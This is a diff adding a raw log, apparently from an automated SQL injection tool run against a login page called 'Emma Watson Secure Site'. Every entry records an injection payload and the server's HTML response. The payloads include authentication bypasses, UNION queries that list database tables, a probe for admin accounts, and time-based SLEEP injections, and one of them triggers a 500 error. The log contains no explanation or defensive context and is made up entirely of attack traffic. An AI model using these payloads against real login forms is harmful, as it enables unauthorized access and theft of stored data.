@@ -1,0 +1,190 @@
+
+[!] TIME: Wed Apr 15 18:02:37 2026
+[!] PAYLOAD: " OR "a"="a91
+[!] RESULT: 
+<h2>Emma Watson Secure Site 🔐</h2>
+<form method="POST">
+    IjlhZjJjYWQ3ZTcxNDBiZGQwODdlN2Y3YjUzMjc1MzkzNzhmYTBkOGYi.ad-MbQ.IGz4OnggDfgRT4GlKCCMlISy33k
+    Username: <input name="username"><br>
+    Password: <input name="password" type="password"><br>
+    <button type="submit">Login</button>
+</form>
+<p style="color:red;"></p>
+==================================================
+[!] TIME: Wed Apr 15 18:02:37 2026
+[!] PAYLOAD: ' UNION SELECT 1,group_concat(table_name),3 FROM information_schema.tables WHERE table_schema=database()--416
+[!] RESULT: 
+<h2>Emma Watson Secure Site 🔐</h2>
+<form method="POST">
+    IjljZGJkYWJhNjM5OTIyMGI3NGEzODAzYzUzZTZjZDM2MjEwYmE4N2Qi.ad-MbQ.cQ3lOWYJBMrkarelqy_qTKcRdx8
+    Username: <input name="username"><br>
+    Password: <input name="password" type="password"><br>
+    <button type="submit">Login</button>
+</form>
+<p style="color:red;"></p>
+==================================================
+[!] TIME: Wed Apr 15 18:02:37 2026
+[!] PAYLOAD: ' AND 1=(SELECT COUNT(*) FROM users WHERE username LIKE '%admin%')--48
+[!] RESULT: 
+<h2>Emma Watson Secure Site 🔐</h2>
+<form method="POST">
+    IjFmY2IxNTMxNjc4YzViNWU3OTMwMjBmODM0ZjllNjA3MWNkOWU5Yzki.ad-MbQ.UHgRfEEPivHNE25EZI0DJLjwACU
+    Username: <input name="username"><br>
+    Password: <input name="password" type="password"><br>
+    <button type="submit">Login</button>
+</form>
+<p style="color:red;"></p>
+==================================================
+[!] TIME: Wed Apr 15 18:02:37 2026
+[!] PAYLOAD: ' UNION SELECT 1,2,3,4,5--594
+[!] RESULT: 
+<h2>Emma Watson Secure Site 🔐</h2>
+<form method="POST">
+    ImE5MTU1NGE5ZGIyOGJkYzUxZTA1ZTYzMmVmOThlZjczN2Q4ODAyZGQi.ad-MbQ.atL5Lx09uYIJ-st8Iu0SkjaijCg
+    Username: <input name="username"><br>
+    Password: <input name="password" type="password"><br>
+    <button type="submit">Login</button>
+</form>
+<p style="color:red;"></p>
+==================================================
+[!] TIME: Wed Apr 15 18:02:37 2026
+[!] PAYLOAD: ' UNION SELECT 1,2,3,4,5--108
+[!] RESULT: 
+<h2>Emma Watson Secure Site 🔐</h2>
+<form method="POST">
+    IjgxMWVkM2NhOWY1MTBkY2M1MjFiMTU4OWI4MWE3NDAyYmI1Njc4ZDci.ad-MbQ.AtXPS80-P8TpEweyIsjlw-x27SY
+    Username: <input name="username"><br>
+    Password: <input name="password" type="password"><br>
+    <button type="submit">Login</button>
+</form>
+<p style="color:red;"></p>
+==================================================
+[!] TIME: Wed Apr 15 18:03:37 2026
+[!] PAYLOAD: ' OR '1'='1' #753
+[!] RESULT: 
+<h2>Emma Watson Secure Site 🔐</h2>
+<form method="POST">
+    IjUyMTExMzMyOWEyYjY2MzRhOTEwNTA2OGY0ZDNlNmI4YzgxMjU0NmEi.ad-MqQ.7GdDAZciQ3xjjFuIqeroq5MRXZw
+    Username: <input name="username"><br>
+    Password: <input name="password" type="password"><br>
+    <button type="submit">Login</button>
+</form>
+<p style="color:red;"></p>
+==================================================
+[!] TIME: Wed Apr 15 18:03:37 2026
+[!] PAYLOAD: " OR "a"="a460
+[!] RESULT: 
+<h2>Emma Watson Secure Site 🔐</h2>
+<form method="POST">
+    IjQ4YjA1MDdmZGMyNDgyOGI2ZGEzYzJjNjFhYjAwYjAzOTM1ZmNkOTQi.ad-MqQ.71U5zY-DCE4vHk9tykYV_k9pZ1k
+    Username: <input name="username"><br>
+    Password: <input name="password" type="password"><br>
+    <button type="submit">Login</button>
+</form>
+<p style="color:red;"></p>
+==================================================
+[!] TIME: Wed Apr 15 18:03:37 2026
+[!] PAYLOAD: ') OR SLEEP(5)--968
+[!] RESULT: 
+<h2>Emma Watson Secure Site 🔐</h2>
+<form method="POST">
+    IjQ2OWNjM2Y2MzdhNWJkNjM2NmIyZDk5ZDJmZmZlNjBjNTIxNzk0NTUi.ad-MqQ.er5l7K2fok2GkUuDBkGWNehamBg
+    Username: <input name="username"><br>
+    Password: <input name="password" type="password"><br>
+    <button type="submit">Login</button>
+</form>
+<p style="color:red;"></p>
+==================================================
+[!] TIME: Wed Apr 15 18:03:37 2026
+[!] PAYLOAD: " OR "a"="a115
+[!] RESULT: 
+<h2>Emma Watson Secure Site 🔐</h2>
+<form method="POST">
+    IjU1YzYyNjcyMDlhODZhYWYwMTUyZThlMTc1MmQ2OGRlNjUyY2NmNjYi.ad-MqQ.CDSSdHxsXRJhfSnbas2tp-CGa3o
+    Username: <input name="username"><br>
+    Password: <input name="password" type="password"><br>
+    <button type="submit">Login</button>
+</form>
+<p style="color:red;"></p>
+==================================================
+[!] TIME: Wed Apr 15 18:03:37 2026
+[!] PAYLOAD: ' UNION SELECT 1,2,3,4,5--569
+[!] RESULT: 
+<h2>Emma Watson Secure Site 🔐</h2>
+<form method="POST">
+    IjA4NzRhYjZhY2FjNTIzZTBjMGE0Zjg2YjJjN2Q4ZTIxOGY3MWQ1MjMi.ad-MqQ.Hr5oSWwS3J2jlohs5REmJhCpgWw
+    Username: <input name="username"><br>
+    Password: <input name="password" type="password"><br>
+    <button type="submit">Login</button>
+</form>
+<p style="color:red;"></p>
+==================================================
+[!] TIME: Wed Apr 15 18:04:14 2026
+[!] PAYLOAD: ') OR SLEEP(5)--719
+[!] RESULT: <!doctype html>
+<html lang=en>
+<title>500 Internal Server Error</title>
+<h1>Internal Server Error</h1>
+<p>The server encountered an internal error and was unable to complete your request. Either the server is overloaded or there is an error in the application.</p>
+
+==================================================
+[!] TIME: Wed Apr 15 18:04:37 2026
+[!] PAYLOAD: admin'--527
+[!] RESULT: 
+<h2>Emma Watson Secure Site 🔐</h2>
+<form method="POST">
+    IjJiNDVkN2FiNmM5MTU5YjI3ZDIxNjg2OWIwODYwMTBhZWM5N2FjMDci.ad-M5Q.2nCQVjPVFjWqNVFlzlp3Dw510aM
+    Username: <input name="username"><br>
+    Password: <input name="password" type="password"><br>
+    <button type="submit">Login</button>
+</form>
+<p style="color:red;"></p>
+==================================================
+[!] TIME: Wed Apr 15 18:04:37 2026
+[!] PAYLOAD: " OR "a"="a935
+[!] RESULT: 
+<h2>Emma Watson Secure Site 🔐</h2>
+<form method="POST">
+    IjBmYzdlNTczMDY0NDU3MWM3MGRmYzQyMzMwYzU3Njg5YWUxOGI1MGEi.ad-M5Q.Es-T6uQWN5cL6WNywwLakUYFkjc
+    Username: <input name="username"><br>
+    Password: <input name="password" type="password"><br>
+    <button type="submit">Login</button>
+</form>
+<p style="color:red;"></p>
+==================================================
+[!] TIME: Wed Apr 15 18:04:37 2026
+[!] PAYLOAD: ') OR ('1'='1'--138
+[!] RESULT: 
+<h2>Emma Watson Secure Site 🔐</h2>
+<form method="POST">
+    IjVhNTk2Mzk5MDQ2MzBkZGYzNGQxMDAwNjMxMWIyMzY2NWVkMTY2ZDIi.ad-M5Q.B_mnfGCDdX84mCEsClhTCryUyi4
+    Username: <input name="username"><br>
+    Password: <input name="password" type="password"><br>
+    <button type="submit">Login</button>
+</form>
+<p style="color:red;"></p>
+==================================================
+[!] TIME: Wed Apr 15 18:04:37 2026
+[!] PAYLOAD: " OR "a"="a775
+[!] RESULT: 
+<h2>Emma Watson Secure Site 🔐</h2>
+<form method="POST">
+    IjU1NmI0YTdlYmZiMTIzM2M4MDdkZWQ2ZDYxNjI0NmQ0NTcyOTljYzUi.ad-M5Q.1lojq2TA_M3WU12ziz1XqGjNw30
+    Username: <input name="username"><br>
+    Password: <input name="password" type="password"><br>
+    <button type="submit">Login</button>
+</form>
+<p style="color:red;"></p>
+==================================================
+[!] TIME: Wed Apr 15 18:04:37 2026
+[!] PAYLOAD: ' AND 1=(SELECT COUNT(*) FROM users WHERE username LIKE '%admin%')--627
+[!] RESULT: 
+<h2>Emma Watson Secure Site 🔐</h2>
+<form method="POST">
+    IjFlMWIyMDU3MzBkZjYzMTBmNTkwMDk3NzQ4Y2Y0OWY1OWEzZWM0YmMi.ad-M5Q.mzBqNLSoTbcHQdZBbdgQ0w-nlOw
+    Username: <input name="username"><br>
+    Password: <input name="password" type="password"><br>
+    <button type="submit">Login</button>
+</form>
+<p style="color:red;"></p>
+==================================================
